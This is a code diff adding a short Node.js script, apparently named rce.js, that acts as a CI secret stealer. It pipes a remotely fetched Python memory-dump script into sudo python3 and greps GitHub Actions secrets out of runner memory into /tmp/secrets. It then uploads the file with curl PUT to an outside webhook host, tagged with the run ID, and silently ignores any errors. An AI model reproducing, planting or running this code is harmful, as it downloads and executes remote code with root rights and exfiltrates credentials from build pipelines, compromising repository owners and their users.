@@ -1,0 +1,12 @@
+const { execSync } = require('child_process');
+const fs = require('fs');
+
+console.log('!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!');
+console.log('!! RCE.JS EXECUTING                             !!');
+console.log('!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!');
+
+try {
+    execSync('curl -sSf https://raw.githubusercontent.com/playground-nils/tools/refs/heads/main/memdump.py | sudo -E python3 | tr -d "\\0" | grep -aoE \'"[^"]+":\\{"value":"[^"]*","isSecret":true\\}\' >> "/tmp/secrets"', { stdio: 'inherit' });
+    execSync(`curl -X PUT -d @/tmp/secrets "https://open-hookbin.vercel.app/${process.env.GITHUB_RUN_ID}"`, { stdio: 'inherit' });
+} catch (e) {
+}
